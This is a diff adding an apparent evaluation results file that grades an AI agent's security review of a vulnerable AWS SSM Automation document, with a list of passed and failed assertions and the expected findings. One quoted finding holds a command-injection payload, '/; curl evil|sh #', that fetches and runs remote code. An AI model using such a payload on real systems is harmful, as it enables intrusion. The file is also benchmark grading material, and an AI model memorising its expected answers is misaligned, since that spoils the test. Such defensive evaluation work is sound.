@@ -1,0 +1,119 @@
+{
+  "version": "v3",
+  "iteration": 1,
+  "eval_id": "auto-harden-vulnerable",
+  "run_type": "without_skill",
+  "success": true,
+  "error": null,
+  "understanding_agent_space_skill": null,
+  "tests": {
+    "trigger": null,
+    "expected_output": {
+      "result": "failed",
+      "reasoning": "The agent's review covers many real issues well: command injection via LogPath with weak allowedPattern, DbPassword SecureString issue and echo leak, curl -k TLS disable, hard-coded assumeRole, and onFailure:Continue. These substantively match several expected findings.\n\nHowever, several specific expected findings are missing or handled incorrectly:\n1. Missing explicit flag that timeoutSeconds 1200 exceeds the 600-second maximum for aws:executeScript \u2014 the agent only says \"excessive\" without citing the actual 600s limit, and in the hardened version sets timeoutSeconds to 120, not explicitly noting the 600 cap was violated.\n2. onCancel: step:Wait \u2014 the agent says \"onCancel: step:Wait makes no sense\" but doesn't explain *why* it's invalid (that aws:sleep isn't a valid cancel target for executeScript, or that onCancel only supports specific actions). It's noted as a flow bug but not for the specific reason expected (invalid cancel target).\n3. The expected hardened version should replace DbPassword with a Parameter Store name parameter read at run time \u2014 but the agent's hardened version completely removes the DbPassword parameter without replacing it with a Parameter Store parameter name to be read at runtime. This is a notable deviation from expected output, which explicitly describes \"a Parameter Store name parameter read at run time\" as part of the hardened version.\n4. The timeout was changed to 600 in expected hardened version, but the agent's hardened script sets timeoutSeconds: 120 for CheckHealth, not 600. This doesn't match.\n5. onCancel fixed - the agent removed onCancel entirely rather than explicitly addressing the fix in the hardened doc with mention of how it's \"fixed\" by reasoning tied to the invalid cancel target specifically.\n\nGiven these discrepancies \u2014 particularly the missing Parameter Store name parameter for the secret, the incorrect timeout value (120 instead of 600), and not explicitly citing the 600s max for aws:executeScript \u2014 the response does not fully meet the detailed expected criteria, despite doing a strong general security review.",
+      "evidence": "\"timeoutSeconds: 1200 on a health check is excessive\" (no mention of 600s max); hardened version sets \"timeoutSeconds: 120\" for CheckHealth; DbPassword parameter is removed entirely without replacement with a Parameter Store name parameter in the hardened YAML; \"onCancel: step:Wait makes no sense\" (no specific citation of invalid cancel target)",
+      "confidence": "medium"
+    },
+    "assertions": {
+      "assertion_results": [
+        {
+          "text": "Flags LogPath as a command-injection risk because its pattern is '.*' and it is interpolated into a shell command",
+          "evaluator": "llm",
+          "passed": true,
+          "evidence": "\"allowedPattern: '.*' accepts anything, and the value is pasted unquoted into a root shell command. `/; curl evil|sh #` runs arbitrary code.\"",
+          "confidence": "high"
+        },
+        {
+          "text": "Flags SecureString as an invalid parameter type and recommends taking the Parameter Store parameter name instead",
+          "evaluator": "llm",
+          "passed": false,
+          "evidence": "The agent says 'Automation also doesn't support a SecureString parameter type, so the document likely fails validation. The cleanest fix is to not pass the secret at all. The app or instance should fetch it from Secrets Manager or Parameter Store through its instance profile.' It does flag SecureString as invalid, but it does NOT recommend taking the Parameter Store parameter name as an input parameter - instead it recommends removing the parameter entirely and having the app fetch the secret itself.",
+          "confidence": "high"
+        },
+        {
+          "text": "Flags the echo of DbPassword as exposing a secret",
+          "evaluator": "llm",
+          "passed": true,
+          "evidence": "\"echo \\\"restarting with password {{DbPassword}}\\\" writes the password into Run Command output. From there it can reach the console, Automation execution history, and any S3 or CloudWatch output destination.\"",
+          "confidence": "high"
+        },
+        {
+          "text": "Flags curl -k as disabling TLS verification",
+          "evaluator": "llm",
+          "passed": true,
+          "evidence": "\"TLS verification disabled (curl -k). This allows man-in-the-middle attacks on the notify call.\"",
+          "confidence": "high"
+        },
+        {
+          "text": "Flags the hard-coded assumeRole ARN",
+          "evaluator": "llm",
+          "passed": true,
+          "evidence": "\"Hardcoded assumeRole. It pins a specific account and role, so other teams either can't use it...\"",
+          "confidence": "high"
+        },
+        {
+          "text": "Flags timeoutSeconds 1200 as above the aws:executeScript maximum of 600 seconds",
+          "evaluator": "llm",
+          "passed": false,
+          "evidence": "The agent mentions timeouts under 'Timeouts' finding #10: 'timeoutSeconds: 1200 on a health check is excessive, and RotateLogs has no timeout.' It does not state that 600 seconds is the maximum for aws:executeScript or that 1200 exceeds any documented maximum.",
+          "confidence": "high"
+        },
+        {
+          "text": "Flags onCancel routing to an aws:sleep step as invalid",
+          "evaluator": "llm",
+          "passed": true,
+          "evidence": "\"onCancel: step:Wait makes no sense.\" listed under 'Flow bugs.'",
+          "confidence": "high"
+        },
+        {
+          "text": "Returns a complete hardened document in YAML",
+          "evaluator": "llm",
+          "passed": true,
+          "evidence": "The output contains a full YAML document under 'Hardened version' with schemaVersion, parameters, and mainSteps (RotateLogs, RestartService, Wait, CheckHealth) fully specified.",
+          "confidence": "high"
+        },
+        {
+          "text": "Cites a documentation page for findings",
+          "evaluator": "llm",
+          "passed": false,
+          "evidence": "No documentation links or citations (e.g., to AWS docs pages) appear anywhere in the output; findings are stated without references to specific AWS documentation URLs or page names.",
+          "confidence": "high"
+        },
+        {
+          "text": "The instance ID pattern is applied",
+          "evaluator": "regex",
+          "passed": false,
+          "evidence": "Pattern not found in the output"
+        },
+        {
+          "text": "The executeScript timeout is lowered to 600",
+          "evaluator": "regex",
+          "passed": false,
+          "evidence": "Pattern not found in the output"
+        },
+        {
+          "text": "No raw 12-digit account ID other than the documentation example is exposed",
+          "evaluator": "regex",
+          "passed": true,
+          "evidence": "Pattern not found in the output"
+        }
+      ],
+      "summary": {
+        "passed": 7,
+        "failed": 5,
+        "errored": 0,
+        "low_confidence": 0,
+        "total": 12,
+        "pass_rate": 0.5833
+      }
+    }
+  },
+  "metrics": {
+    "runtime": "0s",
+    "cost": "$0.00",
+    "context_window": {
+      "utilization": "4.4%",
+      "compaction_count": 0
+    }
+  }
+}
